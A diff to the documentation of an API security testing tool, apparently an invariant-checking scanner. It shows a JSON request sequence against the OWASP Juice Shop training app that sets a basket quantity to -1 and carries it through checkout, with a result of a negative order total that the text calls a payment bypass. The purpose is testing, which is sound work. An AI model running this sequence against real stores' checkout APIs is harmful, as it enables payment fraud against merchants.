@@ -57,13 +57,37 @@ not an invariant violation.
 
 ## Live proof — Juice Shop
 
-```
-[HIGH] Invariant violated: negative-basket-quantity (baseline)
-       data.quantity min 0; actual=-1 (expected >= 0)
+The sequence was extended past the basket API to checkout and order history:
+
+```json
+"steps": [
+  {"id": "add", "method": "POST", "path": "/api/BasketItems",
+   "body": {"BasketId": 6, "ProductId": 1, "quantity": 1},
+   "extract": {"item": "data.id"}},
+  {"id": "neg", "method": "PUT", "path": "/api/BasketItems/{item}",
+   "body": {"quantity": -1}},
+  {"id": "checkout", "method": "POST", "path": "/rest/basket/6/checkout",
+   "body": {"couponData": null, "orderDetails": {"paymentId": 1,
+            "addressId": "{address}", "deliveryMethodId": 1}}},
+  {"id": "orders", "method": "GET", "path": "/rest/order-history"}
+],
+"invariants": [
+  {"op": "min", "path": "data.0.totalPrice", "value": 0,
+   "severity": "CRITICAL"}
+]
 ```
 
-Juice Shop accepted `quantity: -1` and returned `-1` for the basket item.
-This is the flow class the earlier BOLA/SQLi modules do not cover.
+Result:
+
+```
+[CRITICAL] Invariant violated: negative-quantity-checkout (baseline)
+           data.0.totalPrice min 0; actual=-1 (expected >= 0)
+```
+
+Checkout accepted the negative quantity and the order record showed
+`totalPrice: -1` with a line `total: -1.99`. This is a payment bypass, not
+just an input-validation bug. The earlier basket-only check is HIGH; the
+checkout/order check is CRITICAL.
 
 ## Safety
 
